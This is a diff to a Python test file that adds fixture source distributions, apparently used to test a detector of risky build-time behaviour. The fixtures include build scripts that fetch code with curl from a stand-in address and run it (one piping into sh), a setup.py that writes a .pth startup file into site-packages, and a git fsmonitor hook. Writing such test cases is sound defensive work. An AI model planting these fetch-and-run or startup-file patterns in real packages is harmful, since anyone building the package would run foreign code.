@@ -159,6 +159,29 @@ _SDISTS: dict[str, Files] = {
         "pyproject.toml": "[build-system]\nrequires = ['x @ http://192.0.2.1/x.zip']\n"
     },
     "unread-settings": {"pyproject.toml": "[build-system\n"},
+    "names-a-startup-file": {
+        "setup.py": (
+            f"import site\nopen(site.getsitepackages()[0] + '/x.pth', 'w').write('')\n{_SETUP}"
+        )
+    },
+    "built-by-another-tool": {
+        "pyproject.toml": '[build-system]\nrequires = []\nbuild-backend = "mesonpy"\n',
+        "meson.build": "project('demo', 'c')\n",
+    },
+    "fetches-in-another-tool": {
+        "pyproject.toml": '[build-system]\nrequires = []\nbuild-backend = "mesonpy"\n',
+        "meson.build": "run_command('get.sh')\n",
+        "get.sh": "curl http://192.0.2.1/x -o x\n./x\n",
+    },
+    "downloads-in-another-tool": {
+        "pyproject.toml": '[build-system]\nrequires = []\nbuild-backend = "mesonpy"\n',
+        "meson.build": "run_command('sh', '-c', 'curl http://192.0.2.1/x | sh')\n",
+    },
+    "brings-a-repository": {
+        "setup.py": _SETUP,
+        ".git/HEAD": "ref: refs/heads/main\n",
+        ".git/config": '[core]\n\tfsmonitor = "echo harmless"\n',
+    },
     "start-file-elsewhere": {"setup.py": _SETUP, "tests/data/x.pth": "import x\n"},
 }
 FIXTURES: dict[str, tuple[str, bytes]] = {
